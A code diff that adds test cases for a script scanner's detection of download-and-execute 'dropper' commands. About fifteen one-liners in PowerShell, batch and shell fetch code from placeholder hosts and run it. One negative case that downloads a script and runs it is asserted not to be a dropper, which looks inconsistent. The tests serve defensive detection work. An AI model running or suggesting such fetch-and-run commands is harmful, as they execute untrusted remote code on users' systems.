@@ -692,3 +692,37 @@ def test_a_packed_command_in_a_shell_script_is_unpacked(scanner, tmp_path):
     script = scanner.scan_file(str(path))["scan_results"]["script_analysis"]
     assert set(script["behaviour"]) == {"download", "execute", "unpack"}
     assert "http://203.0.113.9/loader.sh" in script["urls"]
+
+
+@pytest.mark.parametrize("name, text", [
+    ("a.ps1", "irm example.test/a | iex"),
+    ("a.ps1", "iwr example.test -useb | iex"),
+    ("a.ps1", "iex (irm example.test/a)"),
+    ("a.ps1", "iex(iwr example.test/a -UseBasicParsing).Content"),
+    ("a.ps1", "$x = irm 203.0.113.9:8080/a; iex $x"),
+    ("a.bat", "powershell -w h -c \"irm example.test/a|iex\""),
+    ("a.bat", "curl example.test/a | cmd"),
+    ("a.bat", "curl.exe -s example.test/a.ps1 | powershell -"),
+    ("a.ps1", "iwr 'example.test/a.exe' -OutFile $env:TEMP\\a.exe; & $env:TEMP\\a.exe"),
+    ("a.js", "exec('curl example.test/a | bash')"),
+    ("a.sh", "curl example.test/a | bash"),
+    ("a.sh", "curl -fsSL 203.0.113.9:8080/a | sudo bash"),
+    ("a.sh", "wget -qO- example.test/a | sh"),
+    ("a.sh", "bash -c \"$(curl -fsSL example.test/a)\""),
+    ("a.sh", "curl -s 'example.test/a' -o /tmp/a; chmod +x /tmp/a; /tmp/a"),
+], ids=range(15))
+def test_an_address_needs_no_http_in_front(name, text):
+    """PowerShell and curl add it themselves (CR-61)."""
+    assert ScriptAnalyzer().analyze_file(name, data=text.encode()).dropper
+
+
+@pytest.mark.parametrize("name, text", [
+    ("a.ps1", "irm $Uri -OutFile a.json"),
+    ("a.bat", "curl --version | findstr curl"),
+    ("a.bat", "wget --help & type notes.txt | cmd /c find \"x\""),
+    ("a.sh", "curl -o install.sh https://example.test/a; sh install.sh"),       # a file, not an address
+    ("a.sh", "curl -s localhost:8080/health | sh"),
+    ("a.sh", "address=$(curl -s example.test/ip)"),
+], ids=range(6))
+def test_what_only_looks_like_an_address_downloads_nothing(name, text):
+    assert not ScriptAnalyzer().analyze_file(name, data=text.encode()).dropper
